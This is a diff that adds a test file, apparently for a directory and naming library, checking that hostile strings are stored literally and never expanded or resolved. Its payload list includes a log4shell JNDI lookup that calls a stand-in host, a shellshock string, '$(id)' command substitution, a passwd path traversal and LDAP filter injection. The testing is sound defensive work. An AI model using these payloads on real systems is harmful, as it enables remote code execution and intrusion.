@@ -1,0 +1,161 @@
+$lang: 1;
+# inert_payloads : the same hostile texts go through names, urls, distinguished names, attribute identifiers, attribute values, filters, binding values, environment properties and dns names.
+# Texts that are valid text (a log4shell lookup string, an environment reference, a shellshock function, `__proto__`, `constructor`, `then`) must be plain data: stored and read back
+# byte for byte, matched only literally, never expanded, never resolved, never leading to a scheme, provider or network use. Texts with CR, LF, NUL or overlong utf8 are refused as text.
+$import: $tk::testkit;
+$import: $sc::value_container;
+$import: $nt::directory_services;
+$buf[MemoryNode:64] nodes;
+$buf[uint8:16384] store;
+$buf[AttributeRow:128] rows;
+$buf[uint8:8192] astore;
+$buf[BindingSchema:2] sch;
+$buf[BindingField:4] flds;
+$buf[uint8:64] nms;
+$buf[uint8:1024] enc;
+$buf[uint8:1024] body;
+$buf[uint8:256] vo;
+$buf[uint8:512] nb;
+$buf[uint8:512] ob;
+$buf[uint8:1024] fb;
+$buf[BindingValueField:2] tv;
+$buf[BindingValueField:2] ovs;
+$buf[uint8:256] tdata;
+$static: MemoryContext g;
+$static: ValueLimits lim;
+$static: BindingSchemaTable tab;
+$static: uint64 payload_checks <- 0;
+# the valid text payloads
+$fn:"payload"(uint64 i) -> &[uint8] {
+    $if (i == 0) { $ret "${jndi:ldap://evil.xa/x}"; }
+    $if (i == 1) { $ret "${env:HOME}"; }
+    $if (i == 2) { $ret "() { :; }; /bin/sh"; }
+    $if (i == 3) { $ret "__proto__"; }
+    $if (i == 4) { $ret "constructor"; }
+    $if (i == 5) { $ret "then"; }
+    $if (i == 6) { $ret "${${::-j}ndi:rmi://evil.xa/x}"; }
+    $if (i == 7) { $ret "$(id) `id` %00 %0d%0a ../../etc/passwd"; }
+    $if (i == 8) { $ret "{{7*7}} <%= 7*7 %> #{7*7}"; }
+    $if (i == 9) { $ret "ldap://evil.xa/dc=x"; }
+    $ret "";
+}
+# the texts that must be refused as text
+$fn:"bad_text"(uint64 i) -> &[uint8] {
+    $if (i == 0) { $ret "a\r\nb"; }
+    $if (i == 1) { $ret "a\0b"; }
+    $if (i == 2) { $ret "a\xc0\xafb"; }
+    $if (i == 3) { $ret "a\xe0\x80\xafb"; }
+    $if (i == 4) { $ret "a\xed\xa0\x80b"; }
+    $if (i == 5) { $ret "a\xf4\x90\x80\x80b"; }
+    $if (i == 6) { $ret "a\x7fb"; }
+    $if (i == 7) { $ret "a\xc2\x85b"; }
+    $if (i == 8) { $ret "a\tb"; }
+    $ret "";
+}
+$fn:"main"() -> int64 {
+    $var: uint64 i <- 0; $var: uint64 l <- 0; $var: uint64 kind <- 0; $var: uint64 sid <- 0; $var: uint64 vl <- 0; $var: uint64 before <- 0; $var: bool b <- false; $var: int64 s <- 0; $var: uint64 end <- 0; $var: uint64 used <- 0; $var: uint64 e2 <- 0;
+    $var: Arr[uint64:1] k1; $var: Arr[uint64:1] n1; $var: Arr[uint64:1] x1; $var: uint64 row <- 0; $var: NamingEnvironment env; $var: NameUrl u; $var: uint64 ok_names <- 0; $var: uint64 ok_values <- 0; $var: uint64 ok_filters <- 0; $var: uint64 ok_attrs <- 0; $var: uint64 ok_dn <- 0;
+    $var: uint64 ok_url <- 0; $var: uint64 ok_env <- 0; $var: uint64 ok_dns <- 0; $var: uint64 ok_bind <- 0; $var: Arr[BindingValueField:2] ov; $var: uint64 bad_total <- 0; $var: uint64 refused <- 0; $var: Arr[uint8:512] odata;
+    tk_init();
+    value_container_limits_make(1, 2, &lim);
+    binding_schema_table_init(&tab, sch[0:2], flds[0:4], nms[0:64]);
+    k1[0] <- BINDING_KIND_TEXT; n1[0] <- 0; x1[0] <- 200;
+    binding_schema_table_add(&tab, 3, "note", 1, k1[0:1], n1[0:1], x1[0:1]);
+    binding_schema_table_freeze(&tab);
+    memory_context_init(&g, nodes[0:64], store[0:16384], rows[0:128], astore[0:8192], &tab, "main");
+    # names: a payload is one component; it is found under its escaped name only
+    i <- 0;
+    $while (i < 10) {
+        $if (composite_name_append("", payload(i), nb[0:512], &l) == NAMING_OK) {
+            before <- memory_context_node_count(&g);
+            $if (memory_context_create_subcontext(&g, nb[0:l]) == NAMING_OK && memory_context_node_count(&g) == before + 1 && memory_context_lookup(&g, nb[0:l], &kind, &sid, vo[0:256], &vl) == NAMING_OK && kind == MEMORY_KIND_CONTEXT) { ok_names += 1; }
+        }
+        i += 1;
+    }
+    tk_check("payload_names_are_plain_components", ok_names == 10 && memory_context_node_count(&g) == 11);
+    tk_check("raw_payload_url_is_not_resolved", memory_context_lookup(&g, "${jndi:ldap://evil.xa/x}", &kind, &sid, vo[0:256], &vl) != NAMING_OK && memory_context_lookup(&g, "ldap://evil.xa/dc=x", &kind, &sid, vo[0:256], &vl) != NAMING_OK);
+    i <- 0; refused <- 0;
+    $while (i < 9) {
+        $if (composite_name_append("", bad_text(i), nb[0:512], &l) == NAMING_ERR_INVALID_TEXT) { refused += 1; }
+        i += 1;
+    }
+    tk_check("bad_text_refused_in_names", refused == 9);
+    # distinguished names
+    i <- 0; refused <- 0;
+    $while (i < 9) {
+        $if (compound_name_normalize(bad_text(i), ob[0:512], &l) != NAMING_OK) { refused += 1; }
+        i += 1;
+    }
+    tk_check("bad_text_refused_in_dn", refused == 9);
+    tk_check("payload_dn_is_data", compound_name_normalize("cn=${jndi:ldap://evil.xa/x},dc=x", ob[0:512], &l) == NAMING_OK && naming_eq(ob[0:l], "cn=${jndi:ldap://evil.xa/x},dc=x"));
+    # urls: nothing with a payload parses
+    i <- 0; ok_url <- 0;
+    $while (i < 10) {
+        $if (i == 0 || i == 1 || i == 2 || i == 6 || i == 7 || i == 8) {
+            $if (composite_name_append("ldap://h.example/", payload(i), nb[0:512], &l) != NAMING_OK || naming_url_parse(nb[0:l], &u) != NAMING_OK) { ok_url += 1; }
+        }
+        i += 1;
+    }
+    tk_check("payload_urls_refused", ok_url == 6 && naming_url_parse("${jndi:ldap://evil.xa/x}", &u) != NAMING_OK && naming_url_parse("ldap://evil.xa/${jndi:ldap://x/y}", &u) == NAMING_ERR_SYNTAX);
+    # attribute identifiers: only valid descriptions; constructor and then are ordinary names, __proto__ is not a description
+    tk_check("attribute_ids", memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "constructor", "c") == NAMING_OK && memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "then", "t") == NAMING_OK && memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "__proto__", "p") == NAMING_ERR_ATTRIBUTE
+        && memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "${jndi:x}", "p") == NAMING_ERR_ATTRIBUTE && memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "a\r\nb", "p") == NAMING_ERR_ATTRIBUTE);
+    tk_check("then_and_constructor_filters", filter_check("(then=t)") == NAMING_OK && filter_check("(__proto__=p)") == NAMING_ERR_SYNTAX);
+    # attribute values: byte exact storage, literal matching
+    i <- 0; ok_values <- 0; ok_filters <- 0;
+    $while (i < 10) {
+        $if (memory_context_modify_attributes(&g, "", ATTRIBUTE_OP_ADD, "description", payload(i)) == NAMING_OK) { ok_values += 1; }
+        i += 1;
+    }
+    tk_check("payload_values_stored", ok_values == 10 && attribute_set_value_count(&g.attrs, 0, "description") == 10);
+    i <- 0;
+    $while (i < 10) {
+        dir_filter_escape(payload(i), ob[0:512], &l);
+        fb[0] <- '('; fb[1] <- 'd'; fb[2] <- 'e'; fb[3] <- 's'; fb[4] <- 'c'; fb[5] <- 'r'; fb[6] <- 'i'; fb[7] <- 'p'; fb[8] <- 't'; fb[9] <- 'i'; fb[10] <- 'o'; fb[11] <- 'n'; fb[12] <- '=';
+        used <- 13; row <- 0;
+        $while (row < l) { fb[used] <- ob[row]; used += 1; row += 1; }
+        fb[used] <- ')'; used += 1;
+        $if (filter_matches(fb[0:used], &g.attrs, 0, &b) == NAMING_OK && b) { ok_filters += 1; }
+        i += 1;
+    }
+    tk_check("escaped_payload_filters_match_literally", ok_filters == 10);
+    tk_check("unescaped_payload_filters_do_not_expand", filter_matches("(description=${jndi:ldap://evil.xa/x})", &g.attrs, 0, &b) == NAMING_OK && b && filter_matches("(description=${env:*})", &g.attrs, 0, &b) == NAMING_OK && b && filter_matches("(description=${jndi:ldap://evil.xa/y})", &g.attrs, 0, &b) == NAMING_OK && !b);
+    tk_check("filter_injection_text_is_structure_free", filter_check("(cn=*)(uid=*)") == NAMING_ERR_SYNTAX && filter_check("(cn=a)(|(uid=*))") == NAMING_ERR_SYNTAX);
+    dir_filter_escape("*)(uid=*", ob[0:512], &l);
+    tk_check("escaped_injection_is_one_value", naming_eq(ob[0:l], "\\2a\\29\\28uid=\\2a"));
+    # binding values: text fields refuse control characters and keep payloads as data
+    i <- 0; ok_bind <- 0;
+    $while (i < 10) {
+        l <- 0;
+        $while (l < payload(i).len && l < 200) { tdata[l] <- payload(i)[l]; l += 1; }
+        tv[0].kind <- BINDING_KIND_TEXT; tv[0].off <- 0; tv[0].len <- l; tv[0].num <- 0;
+        s <- binding_schema_encode(&lim, &tab, 3, tv[0:1], tdata[0:256], body[0:1024], enc[0:1024], 0, &end);
+        $if (s == NAMING_OK && binding_schema_decode(&lim, &tab, 3, enc[0:end >&s 3], 0, ovs[0:2], odata[0:512], &used, &e2) == NAMING_OK && used == l && naming_eq(odata[0:used], payload(i))) { ok_bind += 1; }
+        i += 1;
+    }
+    tk_check("payload_binding_values_roundtrip", ok_bind == 10);
+    i <- 0; refused <- 0;
+    $while (i < 9) {
+        l <- bad_text(i).len; used <- 0;
+        $while (used < l) { tdata[used] <- bad_text(i)[used]; used += 1; }
+        tv[0].kind <- BINDING_KIND_TEXT; tv[0].off <- 0; tv[0].len <- l; tv[0].num <- 0;
+        $if (binding_schema_encode(&lim, &tab, 3, tv[0:1], tdata[0:256], body[0:1024], enc[0:1024], 0, &end) == NAMING_ERR_INVALID_TEXT) { refused += 1; }
+        i += 1;
+    }
+    tk_check("bad_text_refused_in_binding_values", refused == 9);
+    # environment properties
+    naming_environment_init(&env);
+    i <- 0; ok_env <- 0;
+    $while (i < 10) {
+        $if (naming_environment_set(&env, "provider", payload(i)) == NAMING_ERR_PROVIDER_UNKNOWN && naming_environment_set(&env, payload(i), "memory") == NAMING_ERR_PROPERTY_UNKNOWN && naming_environment_set(&env, "count_limit", payload(i)) == NAMING_ERR_SYNTAX) { ok_env += 1; }
+        i += 1;
+    }
+    tk_check("payload_environment_inert", ok_env == 10 && env.provider == PROVIDER_MEMORY && env.count_limit == 1000);
+    # dns names
+    i <- 0; ok_dns <- 0;
+    $while (i < 10) { $if (dns_wire_query_encode(1, payload(i), 1, true, ob[0:512], &l) == NAMING_ERR_SYNTAX || (i == 3 || i == 4 || i == 5) && dns_wire_query_encode(1, payload(i), 1, true, ob[0:512], &l) == NAMING_OK) { ok_dns += 1; } i += 1; }
+    tk_check("payload_dns_names", ok_dns == 10 && dns_wire_query_encode(1, "${jndi:ldap://evil.xa/x}", 1, true, ob[0:512], &l) == NAMING_ERR_SYNTAX);
+    # the context itself: no node was created or changed by any lookup of a payload name
+    tk_check("context_unchanged_by_lookups", memory_context_node_count(&g) == 11);
+    $ret tk_finish();
+}
